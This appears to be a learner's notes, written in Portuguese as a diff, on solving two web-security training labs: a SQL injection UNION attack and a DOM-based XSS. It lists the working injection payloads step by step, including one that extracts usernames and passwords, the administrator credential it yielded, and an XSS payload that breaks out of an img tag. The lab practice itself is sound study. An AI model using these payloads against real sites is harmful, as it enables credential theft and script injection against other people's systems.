@@ -1,1 +1,31 @@
+Lab 1 - SQL injection UNION attack, retrieving data from other tables
+---------------------------------------------------------------------
+Injetado no parametro "category" do filtro de produtos.
+(Na URL os espacos sao enviados como "+".)
 
+1) Descobrir o numero de colunas (retornou 2 colunas, sem erro):
+'+UNION+SELECT+NULL,NULL--
+
+2) Verificar se as colunas aceitam texto:
+'+UNION+SELECT+'abc','def'--
+
+3) Extrair usuarios e senhas (payload final):
+'+UNION+SELECT+username,password+FROM+users--
+
+Credenciais obtidas e usadas no login:
+usuario:  administrator
+senha:    1s41uwwnowf2fv78dmhq
+
+
+Lab 2 - DOM XSS in document.write sink using source location.search
+-------------------------------------------------------------------
+Termo de teste usado para localizar o ponto de reflexao:
+Volcarona
+
+A entrada e refletida dentro do atributo src de uma tag <img>:
+<img src="/resources/images/tracker.gif?searchTerms=Volcarona">
+
+Payload de XSS digitado no campo de busca (fecha a tag <img> e injeta <svg>):
+"><svg onload=alert(1)>
+
+Resultado: execucao de alert(1) no navegador -> lab resolvido.
